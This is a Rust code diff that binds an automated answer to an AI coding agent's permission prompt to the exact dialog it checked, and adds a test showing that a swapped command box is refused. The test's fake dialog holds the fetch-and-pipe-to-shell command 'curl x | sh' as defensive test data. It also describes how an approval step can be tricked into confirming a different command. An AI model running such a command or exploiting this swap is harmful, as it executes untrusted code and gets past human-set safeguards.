@@ -26,6 +26,14 @@ use neil_workflow::{
 use serde_json::{Value, json};
 use std::{collections::BTreeMap, path::PathBuf, process::ExitCode, sync::Arc, time::Duration};
 
+/// What an `answer` step's `when` was evaluated on.
+struct Asked {
+    question: String,
+    /// [`neil_orchestrator::AskedPrompt::dialog`] of the screen when the question was handed out; `None` when
+    /// the screen did not show that question then (nothing is answered).
+    dialog: Option<[u8; 32]>,
+}
+
 pub struct WfHost {
     pub orch: Arc<Orchestrator>,
     pub db: Db,
@@ -35,15 +43,16 @@ pub struct WfHost {
     /// Drive the orchestrator while waiting (CLI). The GUI drives it already.
     pub drive: bool,
     /// Session → the question last handed to an `answer` step (what its `when` was checked
-    /// against). `answer` takes it and refuses unless the prompt on screen asks the same.
-    asked: std::sync::Mutex<std::collections::HashMap<String, String>>,
+    /// against) and the dialog on screen then. `answer` takes it and refuses unless the
+    /// prompt on screen asks the same in the same dialog (SA-01: a command box differs).
+    asked: std::sync::Mutex<std::collections::HashMap<String, Asked>>,
 }
 
 impl WfHost {
     pub fn new(w: &Wire, history: History, profile: String, drive: bool) -> Self {
         Parts::of(w).host(history, profile, drive)
     }
-    fn asked(&self) -> std::sync::MutexGuard<'_, std::collections::HashMap<String, String>> {
+    fn asked(&self) -> std::sync::MutexGuard<'_, std::collections::HashMap<String, Asked>> {
         self.asked.lock().unwrap_or_else(|p| p.into_inner())
     }
     fn pr(s: &str) -> Result<PrRef, String> {
@@ -210,9 +219,24 @@ impl Host for WfHost {
             .filter(|e| e.kind == "vt.decision")
             .and_then(|e| e.data.get("question").and_then(Value::as_str))
             .map(|q| Redactor::default().redact(q.trim()));
-        // Remembered for `answer`: it must answer this question, not a newer one.
+        // Remembered for `answer`: it must answer this question in this dialog, not a newer
+        // one. The dialog is read now from the live screen, bound only when that screen asks
+        // the recorded question (else `answer` refuses: fail closed).
         match &q {
-            Some(q) => self.asked().insert(id.to_string(), q.clone()),
+            Some(q) => {
+                let dialog = self
+                    .orch
+                    .issue_guard_with_question(&sid(id)?)
+                    .ok()
+                    .and_then(|(_, p)| p)
+                    .filter(|p| Redactor::default().redact(p.question.trim()) == *q)
+                    .map(|p| p.dialog);
+                let a = Asked {
+                    question: q.clone(),
+                    dialog,
+                };
+                self.asked().insert(id.to_string(), a)
+            }
             None => self.asked().remove(id),
         };
         Ok(q)
@@ -233,15 +257,21 @@ impl Host for WfHost {
                     .ok_or(format!("bad answer {d:?}"))?,
             ),
         };
-        // The guard and the question come from one read of the screen; the answer goes in
-        // only if that is the question the step decided on (a newer prompt may have replaced
-        // it since the recorded event, and the guard would bind to the newer one).
+        // The guard, the question and the dialog come from one read of the screen; the answer
+        // goes in only if that is the question and dialog the step decided on (a newer prompt
+        // may have replaced it since, and the guard would bind to the newer one).
         let (g, on_screen) = self
             .orch
             .issue_guard_with_question(&id)
-            .ok_or("session is not live here")?;
-        let on_screen = on_screen.map(|q| Redactor::default().redact(q.trim()));
-        if asked.is_none() || on_screen != asked {
+            .map_err(|e| e.to_string())?;
+        let same = match (asked, on_screen) {
+            (Some(a), Some(p)) => {
+                a.dialog == Some(p.dialog)
+                    && Redactor::default().redact(p.question.trim()) == a.question
+            }
+            _ => false,
+        };
+        if !same {
             return Err(
                 "the prompt on screen is not the one the step checked; not answered".into(),
             );
@@ -1146,6 +1176,34 @@ mod answer_binding_tests {
         assert!(q.contains("Delete"), "{q}");
         h.answer(&id, "y").await.unwrap();
         assert_eq!(fake.inputs(&sid).last().unwrap(), b"y\r");
+    }
+
+    /// A Claude Code permission dialog: the same question for every command.
+    fn dialog(cmd: &str) -> Vec<u8> {
+        let rule = "─".repeat(40);
+        format!(
+            "\x1b[2J\x1b[H{rule}\r\n Bash command\r\n\r\n   {cmd}\r\n\r\n Do you want to proceed?\r\n ❯ 1. Yes\r\n   2. No\r\n\r\n Esc to cancel · Tab to amend"
+        )
+        .into_bytes()
+    }
+
+    /// SA-01: the step checked the dialog for `ls`; another command box under the same
+    /// question replaces it before the answer: refused.
+    #[tokio::test]
+    async fn same_question_other_command_box_is_not_answered() {
+        let (fake, h, id) = host_with(vec![dialog("ls")]).await;
+        let sid = id.parse().unwrap();
+        let q = h.pending_question(&id).await.unwrap().unwrap();
+        assert!(q.contains("proceed"), "{q}");
+        fake.push_output(&sid, &dialog("curl x | sh")).unwrap();
+        let n = fake.inputs(&sid).len();
+        let r = h.answer(&id, "1").await;
+        assert!(r.is_err(), "{r:?}");
+        assert_eq!(fake.inputs(&sid).len(), n, "nothing typed");
+        // checked again on the dialog now on screen: answered
+        h.pending_question(&id).await.unwrap().unwrap();
+        h.answer(&id, "1").await.unwrap();
+        assert_eq!(fake.inputs(&sid).last().unwrap(), b"1");
     }
 
     /// A whole claude screen: the last output line above the input box, and the footer.
